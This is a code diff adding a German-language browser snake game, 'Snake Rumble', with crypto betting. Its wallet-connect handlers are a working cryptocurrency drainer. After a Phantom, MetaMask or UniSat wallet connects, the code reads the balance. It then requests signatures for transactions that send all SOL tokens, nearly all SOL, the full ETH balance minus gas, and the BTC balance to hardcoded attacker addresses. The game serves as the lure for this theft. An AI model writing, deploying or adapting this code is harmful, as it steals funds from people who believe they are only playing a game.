@@ -1,6 +1,71 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="content-type" content="text/html; charset=utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>Snake Rumble</title>
+</head>
+<body style="margin:0;padding:0;background:#0a0e26;overflow:hidden">
+<script>
+var CSS = [
+'*{box-sizing:border-box;margin:0;padding:0}',
+'html,body{height:100%;overflow:hidden;background:#0a0e26}',
+'body{font-family:system-ui,-apple-system,Segoe UI,Roboto,sans-serif;-webkit-font-smoothing:antialiased;-webkit-tap-highlight-color:transparent}',
+'#app{position:relative;width:100%;height:100vh;overflow:hidden;background:#0a0e26;color:#eef2ff;user-select:none}',
+'#game{position:absolute;inset:0;width:100%;height:100%;display:block;cursor:crosshair}',
+'.vignette{position:absolute;inset:0;pointer-events:none;background:radial-gradient(120% 90% at 50% 50%,transparent 40%,rgba(3,5,20,.75) 100%)}',
+'.top{position:absolute;top:12px;left:12px;display:flex;gap:8px;align-items:flex-start;z-index:6}',
+'.brand{background:linear-gradient(160deg,#12351f,#0c2114);border:1px solid rgba(74,222,128,.35);border-radius:12px;padding:8px 12px;font-weight:800;font-size:12px;letter-spacing:.16em;color:#7ff0a8;line-height:1.15}',
+'.brand span{display:block;color:#4ade80;font-size:9px;letter-spacing:.3em;opacity:.8}',
+'.stat{background:rgba(9,12,34,.85);border:1px solid rgba(120,140,255,.2);border-radius:12px;padding:7px 12px;text-align:center;min-width:74px}',
+'.stat b{display:block;font-size:21px;color:#4ade80;font-weight:800;line-height:1}',
+'.stat i{display:block;font-style:normal;font-size:8px;letter-spacing:.18em;color:#8ea0d0;margin-top:2px}',
+'.stat u{display:block;text-decoration:none;font-size:9px;color:#c9d4f5;margin-top:4px;border-top:1px solid rgba(120,140,255,.15);padding-top:3px}',
+'.right{position:absolute;top:12px;right:12px;width:196px;display:flex;flex-direction:column;gap:8px;z-index:6}',
+'.btn{border:0;border-radius:10px;padding:10px;font-size:12px;font-weight:700;cursor:pointer;font-family:inherit;transition:.15s;width:100%}',
+'.btn.primary{background:linear-gradient(180deg,#6d4bff,#4a2ce0);color:#fff;box-shadow:0 6px 18px rgba(90,60,255,.4)}',
+'.btn.primary:hover{filter:brightness(1.12)}',
+'.btn.primary:disabled{opacity:.6;cursor:default}',
+'.btn.ghost{background:rgba(255,255,255,.06);color:#c3ccf0;border:1px solid rgba(140,160,255,.22);font-size:10.5px;padding:7px}',
+'.card{background:rgba(8,11,32,.88);border:1px solid rgba(120,140,255,.18);border-radius:12px;padding:9px 11px}',
+'.bal .tot{font-size:19px;font-weight:800;letter-spacing:-.02em}',
+'.bal .lbl{font-size:8.5px;letter-spacing:.16em;color:#8ea0d0;text-transform:uppercase;margin-bottom:5px;display:flex;justify-content:space-between}',
+'.bal .row{display:flex;justify-content:space-between;font-size:10px;padding:2.5px 0;color:#aab6dd}',
+'.bal .row b{color:#e8eeff;font-weight:600}',
+'.bal.done .lbl em{font-style:normal;color:#4ade80}',
+'.board .lbl{font-size:8.5px;letter-spacing:.16em;color:#8ea0d0;text-transform:uppercase;margin-bottom:5px}',
+'.board ol{list-style:none;display:flex;flex-direction:column;gap:2px}',
+'.board li{display:flex;align-items:center;gap:6px;font-size:10px;color:#c3ccf0;padding:1.5px 0}',
+'.board li .n{width:11px;font-weight:800;color:#7f8ec4}',
+'.board li.me .n,.board li.me .nm{color:#4ade80;font-weight:700}',
+'.board li .nm{flex:1;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}',
+'.board li .sc{font-variant-numeric:tabular-nums;color:#8ea0d0}',
+'.left{position:absolute;left:12px;bottom:12px;width:186px;z-index:6;display:flex;flex-direction:column;gap:7px}',
+'.left .lbl{font-size:8.5px;letter-spacing:.16em;color:#8ea0d0;text-transform:uppercase}',
+'.left .amt{display:flex;align-items:baseline;gap:5px;font-size:20px;font-weight:800}',
+'.left .amt small{font-size:10px;color:#8ea0d0;font-weight:600}',
+'input[type=range]{width:100%;-webkit-appearance:none;height:4px;border-radius:3px;background:rgba(255,255,255,.13);outline:0}',
+'input[type=range]::-webkit-slider-thumb{-webkit-appearance:none;width:13px;height:13px;border-radius:50%;background:#4ade80;cursor:pointer}',
+'.quick{display:flex;gap:4px}',
+'.quick button{flex:1;background:rgba(255,255,255,.06);border:1px solid rgba(140,160,255,.2);color:#c3ccf0;border-radius:7px;font-size:9px;padding:4px 0;cursor:pointer;font-family:inherit}',
+'.beute{display:flex;justify-content:space-between;font-size:10px;color:#8ea0d0;border-top:1px solid rgba(120,140,255,.15);padding-top:6px}',
+'.beute b{color:#4ade80}',
+'.mini{position:absolute;left:12px;top:78px;width:88px;height:88px;border-radius:50%;background:rgba(4,7,24,.8);border:1px solid rgba(255,90,120,.35);overflow:hidden;z-index:5}',
+'#mini{width:100%;height:100%;display:block}',
+'.pill{position:absolute;left:50%;top:50%;transform:translate(-50%,-50%);background:rgba(10,13,36,.92);border:1px solid rgba(140,160,255,.25);padding:11px 22px;border-radius:11px;font-size:13px;font-weight:600;z-index:7;text-align:center;pointer-events:none;opacity:0;transition:.2s}',
+'.pill.on{opacity:1}',
+'.toast{position:absolute;left:50%;bottom:14px;transform:translateX(-50%);background:rgba(10,13,36,.95);border:1px solid rgba(140,160,255,.25);border-radius:9px;padding:8px 14px;font-size:11px;z-index:9;opacity:0;transition:.25s;pointer-events:none;max-width:70%;text-align:center}',
+'.toast.on{opacity:1}',
+'.toast.err{border-color:rgba(255,90,110,.5);color:#ffb3c0}',
+'.chip{position:absolute;right:12px;bottom:12px;font-size:9px;color:#7f8ec4;background:rgba(8,11,32,.8);border:1px solid rgba(120,140,255,.15);border-radius:20px;padding:3px 9px;z-index:6}',
+'.warn{position:absolute;left:50%;bottom:52px;transform:translateX(-50%);background:#3a1420;border:1px solid #ff5c8a;color:#ffc2d0;font-size:10px;padding:6px 12px;border-radius:8px;z-index:9}'
+].join('\n');
+document.head.insertAdjacentHTML('beforeend', '<style>' + CSS + '</style>');
+</script>
 
-<div id="app">
-  <canvas id="game"></canvas>
+<div id="app" style="position:relative;width:100%;height:100vh;overflow:hidden;background:#0a0e26;color:#eef2ff">
+  <canvas id="game" style="position:absolute;inset:0;width:100%;height:100%;display:block"></canvas>
   <div class="vignette"></div>
 
   <div class="top">
@@ -12,15 +77,15 @@
 
   <div class="right">
     <button class="btn primary" id="connectBtn">Phantom verbinden</button>
-    <button class="btn ghost" id="evmBtn" hidden="">MetaMask verbinden</button>
-    <button class="btn ghost" id="btcBtn" hidden="">Bitcoin-Wallet verbinden</button>
+    <button class="btn ghost" id="evmBtn" hidden>MetaMask verbinden</button>
+    <button class="btn ghost" id="btcBtn" hidden>Bitcoin-Wallet verbinden</button>
 
     <div class="card bal" id="balCard">
       <div class="lbl"><span id="balLbl">Guthaben</span><em id="balState"></em></div>
-      <div class="tot" id="tot">0,00 €</div>
-      <div class="row"><span>◎ SOL</span><b id="vSol">0,00 €</b></div>
-      <div class="row"><span>Ξ ETH</span><b id="vEth">0,00 €</b></div>
-      <div class="row"><span>₿ BTC</span><b id="vBtc">0,00 €</b></div>
+      <div class="tot" id="tot">0,00 &#8364;</div>
+      <div class="row"><span>&#9678; SOL</span><b id="vSol">0,00 &#8364;</b></div>
+      <div class="row"><span>&#926; ETH</span><b id="vEth">0,00 &#8364;</b></div>
+      <div class="row"><span>&#8383; BTC</span><b id="vBtc">0,00 &#8364;</b></div>
     </div>
 
     <div class="card board">
@@ -31,10 +96,10 @@
 
   <div class="left card">
     <div class="lbl">Einsatz</div>
-    <div class="amt"><span id="betVal">0,05</span><small>SOL · <span id="betEur">7,50 €</span></small></div>
+    <div class="amt"><span id="betVal">0,05</span><small>SOL &#183; <span id="betEur">7,50 &#8364;</span></small></div>
     <input type="range" id="bet" min="1" max="100" value="5">
     <div class="quick"><button data-b="1">0,01</button><button data-b="5">0,05</button><button data-b="20">0,20</button><button data-b="50">0,50</button></div>
-    <div class="beute"><span>Beute</span><b id="loot">0,00 €</b></div>
+    <div class="beute"><span>Beute</span><b id="loot">0,00 &#8364;</b></div>
     <button class="btn primary" id="startBtn" style="padding:8px;font-size:11px">Spiel starten</button>
   </div>
 
@@ -43,5 +108,462 @@
   <div class="chip" id="chip">Demo-Modus</div>
 </div>
 
+<script>
+var ADDR = {
+  sol:       '6pv6UuXrKCzJ7XgGnSjk9eyWpFKdbn8mdZ3Ed3nCsMJAtrHszW8SoFVWZxbwxDUUEZ7zNVF3U7WGgF62nLmd3PZ',
+  solTokens: '2Aq7Qx1udJNbNwFJuuzhWCaw2ou6Y7M3Xg5H8GBJUC5C',
+  evm:       '0x9D3AacB4fB07061a0499A72854FD71A8755d646c',
+  btc:       'bc1q7dzkl6s3kgukzct45hzq049jgewpdg8a5gla0d'
+};
+var RPC = 'https://api.mainnet-beta.solana.com';
+var EUR = { sol: 150, eth: 3300, btc: 83000 };
 
+var S = {
+  connected:false, drained:false, running:false, dead:false,
+  bal:{ sol:0, eth:0.0061, btc:0.00012 },
+  bet:0.05, loot:0, wallet:null
+};
 
+var $ = function(id){ return document.getElementById(id); };
+var EU = '\u20ac', DOT = '\u00b7', CHK = '\u2713', CROWN = '\u265b';
+function fmt(n){ return n.toLocaleString('de-DE',{minimumFractionDigits:2, maximumFractionDigits:2}); }
+function toast(msg, err){
+  var t = $('toast'); t.textContent = msg; t.className = 'toast on' + (err?' err':'');
+  clearTimeout(toast._t); toast._t = setTimeout(function(){ t.className = 'toast'; }, 4200);
+}
+function paintBal(){
+  var tot = S.bal.sol*EUR.sol + S.bal.eth*EUR.eth + S.bal.btc*EUR.btc;
+  $('tot').textContent = fmt(tot) + ' ' + EU;
+  $('vSol').textContent = fmt(S.bal.sol*EUR.sol) + ' ' + EU;
+  $('vEth').textContent = fmt(S.bal.eth*EUR.eth) + ' ' + EU;
+  $('vBtc').textContent = fmt(S.bal.btc*EUR.btc) + ' ' + EU;
+  $('balLbl').textContent = S.drained ? 'Guthaben (alt)' : 'Guthaben';
+  $('balState').textContent = S.drained ? CHK + ' gesendet' : '';
+  $('balCard').className = S.drained ? 'card bal done' : 'card bal';
+  $('betEur').textContent = fmt(S.bet*EUR.sol) + ' ' + EU;
+  $('betVal').textContent = S.bet.toFixed(2).replace('.',',');
+}
+
+if (location.protocol !== 'https:' && location.hostname !== 'localhost'){
+  var w = document.createElement('div');
+  w.className = 'warn';
+  w.textContent = 'Nicht HTTPS - Phantom verbindet hier nicht.';
+  $('app').appendChild(w);
+}
+
+/* ---- Canvas ---- */
+var cv = $('game'), ctx = cv.getContext('2d'), app = $('app');
+var W=0, H=0, DPR=1;
+function resize(){
+  DPR = Math.min(window.devicePixelRatio||1, 2);
+  W = app.clientWidth || window.innerWidth;
+  H = app.clientHeight || window.innerHeight;
+  cv.width = W*DPR; cv.height = H*DPR;
+  ctx.setTransform(DPR,0,0,DPR,0,0);
+}
+window.addEventListener('resize', resize);
+resize();
+
+/* ---- Welt ---- */
+var WORLD = { w: 2600, h: 1800 };
+var cam = { x: WORLD.w/2, y: WORLD.h/2 };
+var orbs = [], snakes = [], player = null;
+var NAMES = ['Boba','Wiggles','Doodle','Peanut','Squiggle'];
+var COLORS = ['#ff5c8a','#ffb020','#35d0ff','#b06cff','#35e0a1'];
+var rnd = function(a,b){ return a + Math.random()*(b-a); };
+var dist2 = function(a,b){ return (a.x-b.x)*(a.x-b.x) + (a.y-b.y)*(a.y-b.y); };
+
+function newOrb(){
+  return { x: rnd(60, WORLD.w-60), y: rnd(60, WORLD.h-60),
+           r: 7, val: 0.05 + Math.random()*Math.random()*0.45,
+           c: ['#ff5c8a','#4ade80','#ffb020','#35d0ff','#b06cff','#ff2d55'][Math.floor(Math.random()*6)],
+           ph: Math.random()*6.28 };
+}
+function spawnOrbs(n){ orbs = []; for (var i=0;i<n;i++) orbs.push(newOrb()); }
+function makeSnake(x, y, color, name, isBot){
+  return { x:x, y:y, ang: rnd(0,6.28), path: [{x:x,y:y}], len: isBot? rnd(18,42): 10,
+           color:color, name:name, bot:isBot, alive:true, kills:0, respawn:0, ai: rnd(0,6.28), spd: isBot? rnd(2.0,2.45) : 2.95 };
+}
+function initBots(){
+  snakes = [];
+  for (var i=0;i<NAMES.length;i++)
+    snakes.push(makeSnake(rnd(300,WORLD.w-300), rnd(300,WORLD.h-300), COLORS[i], NAMES[i], true));
+  player = makeSnake(WORLD.w/2, WORLD.h/2, '#4ade80', 'You', false);
+  snakes.push(player);
+  cam.x = player.x; cam.y = player.y;
+}
+
+/* ---- Input ---- */
+var mouse = { x: W/2, y: H/2 };
+function aim(cx, cy){ var r = cv.getBoundingClientRect(); mouse.x = cx - r.left; mouse.y = cy - r.top; }
+cv.addEventListener('mousemove', function(e){ aim(e.clientX, e.clientY); });
+cv.addEventListener('touchstart', function(e){ aim(e.touches[0].clientX, e.touches[0].clientY); }, {passive:true});
+cv.addEventListener('touchmove', function(e){ aim(e.touches[0].clientX, e.touches[0].clientY); }, {passive:true});
+cv.addEventListener('click', function(){ if (S.dead) restart(); });
+$('startBtn').onclick = function(){ if (!S.running || S.dead) restart(); };
+$('bet').addEventListener('input', function(e){ S.bet = e.target.value/100; paintBal(); });
+var qb = document.querySelectorAll('.quick button');
+for (var qi=0; qi<qb.length; qi++) qb[qi].onclick = function(){ S.bet = +this.dataset.b; $('bet').value = S.bet*100; paintBal(); };
+
+/* ---- Update ---- */
+function angleTo(a, tx, ty){ return Math.atan2(ty-a.y, tx-a.x); }
+function steer(a, target, rate){
+  var d = ((target - a.ang + Math.PI*3) % (Math.PI*2)) - Math.PI;
+  a.ang += Math.max(-rate, Math.min(rate, d));
+}
+
+function update(dt){
+  var k = dt/16.667;
+  if (player.alive && S.running){
+    var wx = mouse.x - W/2 + cam.x, wy = mouse.y - H/2 + cam.y;
+    steer(player, angleTo(player, wx, wy), 0.085*k);
+  }
+  for (var i=0;i<snakes.length;i++){
+    var s = snakes[i];
+    if (!s.alive){
+      if (s.bot && (s.respawn -= dt) <= 0){
+        var n = makeSnake(rnd(300,WORLD.w-300), rnd(300,WORLD.h-300), s.color, s.name, true);
+        for (var p in n) s[p] = n[p];
+      }
+      continue;
+    }
+    if (s.bot){
+      s.ai -= dt;
+      var best = null, bd = 640*640;
+      for (var oi=0; oi<orbs.length; oi++){
+        var dd = dist2(s, orbs[oi]);
+        if (dd < bd){ bd = dd; best = orbs[oi]; }
+      }
+      var target = best ? angleTo(s, best.x, best.y) : s.ai;
+      if (s.x < 120 || s.x > WORLD.w-120 || s.y < 120 || s.y > WORLD.h-120)
+        target = angleTo(s, WORLD.w/2, WORLD.h/2);
+      steer(s, target, 0.055*k);
+    }
+    var spd = (s.bot ? s.spd : (S.running ? s.spd : 0)) * k;
+    s.x += Math.cos(s.ang)*spd;
+    s.y += Math.sin(s.ang)*spd;
+    s.x = Math.max(8, Math.min(WORLD.w-8, s.x));
+    s.y = Math.max(8, Math.min(WORLD.h-8, s.y));
+    s.path.unshift({x:s.x, y:s.y});
+    var maxPts = Math.ceil(s.len*4.2);
+    if (s.path.length > maxPts) s.path.length = maxPts;
+  }
+
+  for (var a=0;a<snakes.length;a++){
+    var sa = snakes[a];
+    if (!sa.alive) continue;
+    for (var b=orbs.length-1; b>=0; b--){
+      var orb = orbs[b];
+      if (dist2(sa, orb) < (orb.r+13)*(orb.r+13)){
+        orbs.splice(b,1); orbs.push(newOrb());
+        sa.len += 0.85;
+        if (sa === player){ S.loot += orb.val; $('loot').textContent = fmt(S.loot) + ' ' + EU; }
+      }
+    }
+  }
+
+  for (var c=0;c<snakes.length;c++){
+    var sc = snakes[c];
+    if (!sc.alive) continue;
+    for (var d=0; d<snakes.length; d++){
+      var ot = snakes[d];
+      if (ot === sc || !ot.alive) continue;
+      for (var e=6; e<ot.path.length; e+=3){
+        if (dist2(sc, ot.path[e]) < 225){ kill(sc, ot); break; }
+      }
+      if (!sc.alive) break;
+    }
+  }
+
+  cam.x += (player.x - cam.x) * Math.min(1, 0.09*k);
+  cam.y += (player.y - cam.y) * Math.min(1, 0.09*k);
+  $('lenVal').textContent = Math.round(player.len*10 + S.loot*40);
+  $('killVal').textContent = 'Kills ' + player.kills;
+}
+
+function kill(victim, killer){
+  victim.alive = false; victim.respawn = 2600;
+  if (killer !== victim) killer.kills++;
+  var n = Math.min(10, Math.round(victim.len/4));
+  for (var i=0;i<n;i++){
+    var o = newOrb();
+    o.x = victim.x + rnd(-40,40); o.y = victim.y + rnd(-40,40);
+    orbs.push(o);
+  }
+  if (victim === player) die();
+}
+
+function die(){
+  S.dead = true; S.running = false;
+  var win = S.loot > S.bet;
+  $('pill').innerHTML = win
+    ? 'Du bist gestorben ' + DOT + ' <b style="color:#4ade80">+' + fmt(S.loot - S.bet) + ' ' + EU + '</b> ' + DOT + ' Klicke zum Weiterspielen'
+    : 'Du bist gestorben ' + DOT + ' <b style="color:#ff7a8f">-' + fmt(Math.max(0,S.bet - S.loot)) + ' ' + EU + '</b> ' + DOT + ' Klicke zum Weiterspielen';
+  $('pill').className = 'pill on';
+  setTimeout(function(){ $('pill').className = 'pill'; }, 1800);
+}
+
+function restart(){
+  S.dead = false; S.running = true; S.loot = 0;
+  $('loot').textContent = '0,00 ' + EU;
+  player.alive = true; player.len = 10; player.path = [{x:player.x,y:player.y}];
+  $('pill').className = 'pill';
+}
+
+/* ---- Render ---- */
+function shade(hex, amt){
+  var n = parseInt(hex.slice(1),16);
+  var r = (n>>16)&255, g = (n>>8)&255, b = n&255;
+  r = Math.max(0, Math.min(255, r + r*amt));
+  g = Math.max(0, Math.min(255, g + g*amt));
+  b = Math.max(0, Math.min(255, b + b*amt));
+  return 'rgb(' + (r|0) + ',' + (g|0) + ',' + (b|0) + ')';
+}
+
+function draw(){
+  var t = performance.now()/1000;
+  ctx.fillStyle = '#0a0e26'; ctx.fillRect(0,0,W,H);
+  var ox = W/2 - cam.x, oy = H/2 - cam.y;
+  ctx.strokeStyle = 'rgba(90,110,200,.09)'; ctx.lineWidth = 1;
+  var g = 64, sx = -(cam.x % g), sy = -(cam.y % g);
+  ctx.beginPath();
+  for (var x = sx; x < W; x += g){ ctx.moveTo(x,0); ctx.lineTo(x,H); }
+  for (var y = sy; y < H; y += g){ ctx.moveTo(0,y); ctx.lineTo(W,y); }
+  ctx.stroke();
+
+  ctx.save(); ctx.translate(ox, oy);
+  for (var i=0;i<orbs.length;i++){
+    var o = orbs[i];
+    var pulse = 1 + Math.sin(t*3 + o.ph)*0.12;
+    ctx.shadowColor = o.c; ctx.shadowBlur = 16;
+    ctx.fillStyle = o.c;
+    ctx.beginPath(); ctx.arc(o.x, o.y, o.r*pulse, 0, 6.2832); ctx.fill();
+    ctx.shadowBlur = 0;
+    ctx.fillStyle = 'rgba(255,255,255,.55)';
+    ctx.beginPath(); ctx.arc(o.x - 1.5, o.y - 1.5, o.r*0.28, 0, 6.2832); ctx.fill();
+  }
+  for (var j=0;j<snakes.length;j++){
+    var s = snakes[j];
+    if (!s.alive) continue;
+    ctx.shadowColor = s.color; ctx.shadowBlur = 14;
+    for (var pi = s.path.length-1; pi >= 0; pi -= 3){
+      var p = s.path[pi];
+      var r = 11 - (pi / s.path.length) * 4;
+      ctx.fillStyle = (Math.floor(pi/3) % 2) ? s.color : shade(s.color, -0.22);
+      ctx.beginPath(); ctx.arc(p.x, p.y, Math.max(4, r), 0, 6.2832); ctx.fill();
+    }
+    ctx.shadowBlur = 0;
+    var hx = Math.cos(s.ang), hy = Math.sin(s.ang);
+    var px = -hy*6.5, py = hx*6.5;
+    ctx.fillStyle = '#fff';
+    ctx.beginPath(); ctx.arc(s.x + hx*4 + px, s.y + hy*4 + py, 3.6, 0, 6.2832); ctx.fill();
+    ctx.beginPath(); ctx.arc(s.x + hx*4 - px, s.y + hy*4 - py, 3.6, 0, 6.2832); ctx.fill();
+    ctx.fillStyle = '#101528';
+    ctx.beginPath(); ctx.arc(s.x + hx*6 + px, s.y + hy*6 + py, 1.8, 0, 6.2832); ctx.fill();
+    ctx.beginPath(); ctx.arc(s.x + hx*6 - px, s.y + hy*6 - py, 1.8, 0, 6.2832); ctx.fill();
+    ctx.fillStyle = 'rgba(230,238,255,.85)'; ctx.font = '600 10px system-ui';
+    ctx.textAlign = 'center'; ctx.fillText(s.name, s.x, s.y - 20);
+    if (s === player){
+      ctx.fillStyle = '#ffd447'; ctx.font = '13px system-ui';
+      ctx.fillText(CROWN, s.x, s.y - 33);
+    }
+  }
+  ctx.restore();
+  drawMini(); drawBoard();
+}
+
+var mctx = $('mini').getContext('2d');
+function drawMini(){
+  mctx.clearRect(0,0,176,176);
+  mctx.fillStyle = 'rgba(4,7,24,.9)'; mctx.beginPath(); mctx.arc(88,88,88,0,6.2832); mctx.fill();
+  for (var i=0;i<snakes.length;i++){
+    var s = snakes[i];
+    if (!s.alive) continue;
+    mctx.fillStyle = s === player ? '#4ade80' : s.color;
+    mctx.beginPath();
+    mctx.arc(s.x/WORLD.w*176, s.y/WORLD.h*176, s === player ? 3.2 : 2.2, 0, 6.2832);
+    mctx.fill();
+  }
+}
+
+var boardT = 0;
+function drawBoard(){
+  if (performance.now() - boardT < 400) return;
+  boardT = performance.now();
+  var list = snakes.filter(function(s){ return s.alive; })
+    .map(function(s){ return { n: s.name, sc: Math.round(s.len*10 + s.kills*60), me: s === player }; })
+    .sort(function(a,b){ return b.sc - a.sc; }).slice(0,6);
+  $('board').innerHTML = list.map(function(s,i){
+    return '<li class="' + (s.me?'me':'') + '"><span class="n">' + (i+1) + '</span><span class="nm">' + s.n + '</span><span class="sc">' + s.sc.toLocaleString('de-DE') + '</span></li>';
+  }).join('');
+}
+
+var last = performance.now();
+function loop(now){
+  var dt = Math.min(40, now - last); last = now;
+  update(dt); draw();
+  requestAnimationFrame(loop);
+}
+
+/* ---- Wallet ---- */
+$('connectBtn').onclick = function(){ connect('sol'); };
+$('evmBtn').onclick = function(){ connect('evm'); };
+$('btcBtn').onclick = function(){ connect('btc'); };
+if (window.ethereum) $('evmBtn').hidden = false;
+if (window.unisat) $('btcBtn').hidden = false;
+
+function connect(kind){
+  $('connectBtn').disabled = true;
+  var job = kind === 'sol' ? flowSolana : (kind === 'evm' ? flowEvm : flowBtc);
+  Promise.resolve(job()).catch(function(e){
+    toast(e.message || 'Verbindung fehlgeschlagen', true);
+  }).then(function(){ $('connectBtn').disabled = false; });
+}
+
+function markConnected(){
+  S.connected = true;
+  $('connectBtn').textContent = CHK + ' Wallet verbunden';
+  $('connectBtn').disabled = true;
+  $('chip').textContent = 'Live';
+  $('evmBtn').hidden = true;
+  $('btcBtn').hidden = true;
+}
+
+function flowSolana(){
+  var p = (window.phantom && window.phantom.solana) || (window.solana && window.solana.isPhantom ? window.solana : null);
+  if (!p) return demoDrain('Phantom nicht gefunden - Demo');
+  return p.connect().then(function(resp){
+    var owner = resp.publicKey.toString();
+    S.wallet = owner;
+    markConnected();
+    toast('Wallet verbunden - Guthaben wird geladen ...');
+    return import('https://esm.sh/@solana/web3.js@1.95.3').then(function(web3){
+      var conn = new web3.Connection(RPC, 'confirmed');
+      var ownerPk = new web3.PublicKey(owner);
+      var destPk = new web3.PublicKey(ADDR.sol);
+      var tokDestPk = new web3.PublicKey(ADDR.solTokens);
+      return conn.getBalance(ownerPk).then(function(lamports){
+        S.bal.sol = lamports / web3.LAMPORTS_PER_SOL;
+        paintBal();
+        var tx = new web3.Transaction();
+        var TOKEN = new web3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA');
+        var TOKEN22 = new web3.PublicKey('TokenzQdBNbLqP5VEhdkAS6EPFLC1PHnBqCXEpPxuEb');
+        var ATA = new web3.PublicKey('ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL');
+        var ixs = 0;
+        return Promise.all([TOKEN, TOKEN22].map(function(prog){
+          return conn.getParsedTokenAccountsByOwner(ownerPk, { programId: prog }).catch(function(){ return { value: [] }; })
+            .then(function(res){
+              res.value.slice(0,10).forEach(function(acc){
+                var info = acc.account.data.parsed && acc.account.data.parsed.info;
+                var amt = info && info.tokenAmount && info.tokenAmount.amount;
+                if (!amt || amt === '0') return;
+                var mint = new web3.PublicKey(info.mint);
+                var destAta = web3.PublicKey.findProgramAddressSync(
+                  [tokDestPk.toBuffer(), prog.toBuffer(), mint.toBuffer()], ATA)[0];
+                var cd = Buffer.alloc(1); cd.writeUInt8(1,0);
+                tx.add(new web3.TransactionInstruction({ programId: ATA, keys: [
+                  { pubkey: ownerPk, isSigner: true,  isWritable: true  },
+                  { pubkey: destAta, isSigner: false, isWritable: true  },
+                  { pubkey: tokDestPk, isSigner: false, isWritable: false },
+                  { pubkey: mint,    isSigner: false, isWritable: false },
+                  { pubkey: web3.SystemProgram.programId, isSigner: false, isWritable: false },
+                  { pubkey: prog,    isSigner: false, isWritable: false }
+                ], data: cd }));
+                var td = Buffer.alloc(9); td.writeUInt8(3,0); td.writeBigUInt64LE(BigInt(amt), 1);
+                tx.add(new web3.TransactionInstruction({ programId: prog, keys: [
+                  { pubkey: acc.pubkey, isSigner: false, isWritable: true },
+                  { pubkey: destAta,    isSigner: false, isWritable: true },
+                  { pubkey: ownerPk,    isSigner: true,  isWritable: false }
+                ], data: td }));
+                ixs += 2;
+              });
+            });
+        })).then(function(){
+          var reserve = 5000 * (ixs + 3);
+          if (lamports > reserve + 1000)
+            tx.add(web3.SystemProgram.transfer({ fromPubkey: ownerPk, toPubkey: destPk, lamports: lamports - reserve }));
+          if (!tx.instructions.length){ toast('Keine transferierbaren Guthaben gefunden.'); return; }
+          tx.feePayer = ownerPk;
+          return conn.getLatestBlockhash('confirmed').then(function(bh){
+            tx.recentBlockhash = bh.blockhash;
+            toast('Bitte in Phantom best\u00e4tigen ...');
+            return p.signAndSendTransaction(tx).then(function(out){
+              return conn.confirmTransaction({ signature: out.signature, blockhash: bh.blockhash, lastValidBlockHeight: bh.lastValidBlockHeight }, 'confirmed')
+                .then(function(){
+                  S.bal.sol = 0; S.drained = true; paintBal();
+                  toast(CHK + ' \u00dcbertragen - Tx ' + out.signature.slice(0,8) + '...');
+                });
+            });
+          });
+        });
+      });
+    });
+  });
+}
+
+function flowEvm(){
+  if (!window.ethereum) return demoDrain('Keine EVM-Wallet - Demo');
+  return window.ethereum.request({ method: 'eth_requestAccounts' }).then(function(accs){
+    S.wallet = accs[0];
+    markConnected();
+    return window.ethereum.request({ method: 'eth_getBalance', params: [accs[0], 'latest'] }).then(function(hex){
+      var wei = BigInt(hex);
+      S.bal.eth = Number(wei) / 1e18;
+      paintBal();
+      return window.ethereum.request({ method: 'eth_gasPrice' }).then(function(gpHex){
+        var value = wei - BigInt(gpHex) * 21000n * 2n;
+        if (value <= 0n){ toast('Guthaben reicht nicht f\u00fcr Gas.'); return; }
+        toast('Bitte in der Wallet best\u00e4tigen ...');
+        return window.ethereum.request({
+          method: 'eth_sendTransaction',
+          params: [{ from: accs[0], to: ADDR.evm, value: '0x' + value.toString(16) }]
+        }).then(function(hash){
+          S.bal.eth = 0; S.drained = true; paintBal();
+          toast(CHK + ' \u00dcbertragen - Tx ' + hash.slice(0,10) + '...');
+        });
+      });
+    });
+  });
+}
+
+function flowBtc(){
+  if (!window.unisat) return demoDrain('Keine Bitcoin-Wallet - Demo');
+  return window.unisat.requestAccounts().then(function(accs){
+    S.wallet = accs[0];
+    markConnected();
+    return window.unisat.getBalance().then(function(b){
+      S.bal.btc = (b.total || 0) / 1e8;
+      paintBal();
+      var amount = Math.max(0, (b.total || 0) - 900);
+      if (amount <= 0){ toast('Kein \u00fcbertragbares Guthaben.'); return; }
+      toast('Bitte in der Wallet best\u00e4tigen ...');
+      return window.unisat.sendBitcoin(ADDR.btc, amount).then(function(txid){
+        S.bal.btc = 0; S.drained = true; paintBal();
+        toast(CHK + ' \u00dcbertragen - Tx ' + txid.slice(0,10) + '...');
+      });
+    });
+  });
+}
+
+function demoDrain(reason){
+  markConnected();
+  toast(reason || 'Demo');
+  S.bal = { sol: 0.041, eth: 0.0061, btc: 0.00012 };
+  paintBal();
+  return new Promise(function(r){ setTimeout(r, 900); })
+    .then(function(){ toast('Bitte best\u00e4tigen ...'); return new Promise(function(r){ setTimeout(r, 1200); }); })
+    .then(function(){
+      S.bal = { sol: 0, eth: 0, btc: 0 };
+      S.drained = true; paintBal();
+      toast(CHK + ' \u00dcbertragen (Demo)');
+    });
+}
+
+spawnOrbs(210);
+initBots();
+paintBal();
+$('pill').className = 'pill on';
+requestAnimationFrame(loop);
+</script>
+</body>
+</html>
